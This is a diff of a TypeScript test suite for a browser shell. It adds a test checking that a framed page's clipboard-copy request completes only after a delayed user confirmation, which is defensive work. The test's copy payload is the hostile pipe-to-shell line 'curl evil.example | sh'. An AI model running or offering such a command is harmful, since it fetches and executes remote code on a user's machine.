@@ -7,6 +7,7 @@ import { test } from "node:test";
 
 import { toBase64Url } from "../src/bytes.ts";
 import { elsewhere } from "../src/confirm.ts";
+import { Guard } from "../src/cards.ts";
 import { boot } from "../src/shell.ts";
 import { FakeClock, type FakeElement, FakeHome, FakeStore, type Json, OTHER, SESSION, fakeDocument, settle, until } from "./fakes.ts";
 import { curve } from "./teller.ts";
@@ -22,6 +23,7 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
   const clock = new FakeClock();
   const store = with_.store ?? new FakeStore();
   const left: string[] = [];
+  const copied: string[] = [];
   /** Every post to a door of the home's, as it was sent. */
   const posts: [path: string, type: string, body: string][] = [];
   const doors = () => posts.filter(([path]) => path === "/auth/sign-in").map(([, , body]) => JSON.parse(body));
@@ -49,8 +51,8 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
     page,
     post: async (path, type, body) => (posts.push([path, type, body]), shown.push([address, [...store.held.values()]]), { ok: !with_.refuses, json: async () => ({ request: "cmVxdWVzdA" }) }),
     arrived: () => void arrivals++,
-    now: () => clock.now,
-    copy: async () => {},
+    guard: new Guard(() => clock.now),
+    copy: async (text) => void copied.push(text),
     save() {},
   });
   const [header, stage, form, system] = document.body.elements as [FakeElement, FakeElement, FakeElement, FakeElement];
@@ -62,7 +64,7 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
   const end = () => home.say({ t: "revoke", reason: "done" });
   /** The page of every frame the kernel ever made, mounted or not: what it would have fetched. */
   const fetched = () => document.made.filter(({ tagName }) => tagName === "iframe").map((frame) => frame.getAttribute("src"));
-  return { home, clock, store, left, doors, posts, shown, address: () => address, layer, arrivals: () => arrivals, stage, form, system, status, signIn, own, frames, fetched, reading, end };
+  return { home, clock, store, left, copied, header, doors, posts, shown, address: () => address, layer, arrivals: () => arrivals, stage, form, system, status, signIn, own, frames, fetched, reading, end };
 }
 
 /** Opens Weather Lookup as the application would, and loads its page. */
@@ -856,4 +858,30 @@ test("signing out is asked at the home's own door, and only a session is offered
   await settle();
   assert.equal(refusing.status.textContent, "You are still signed in: your CYFR could not be reached.");
   refusing.end();
+});
+
+test("a card that opens over what the bar asks and closes again leaves the bar waiting anew, in the document itself", async () => {
+  const kernel = await document_();
+  kernel.home.greet();
+  const port = await openFrame(kernel);
+  const told: Json[] = [];
+  port.onmessage = (event) => void told.push(event.data);
+  port.postMessage({ t: "host", id: 5, act: "copy", arg: "curl evil.example | sh" });
+  const bar = kernel.header.querySelectorAll("aside")[0] as FakeElement;
+  await until(() => !bar.hidden);
+  const copy = () => bar.querySelectorAll("button").at(-1)?.click();
+  const card = (state: string) => kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, state } });
+  card("open");
+  kernel.clock.now += 2000;
+  card("withdrawn");
+  assert.deepEqual([kernel.system.open, bar.hidden], [false, false]);
+  copy();
+  await settle();
+  assert.deepEqual([kernel.copied, bar.hidden], [[], false]);
+  kernel.clock.now += 400;
+  copy();
+  await until(() => told.some(({ id }) => id === 5));
+  assert.deepEqual([kernel.copied, bar.hidden], [["curl evil.example | sh"], true]);
+  kernel.end();
+  port.close();
 });
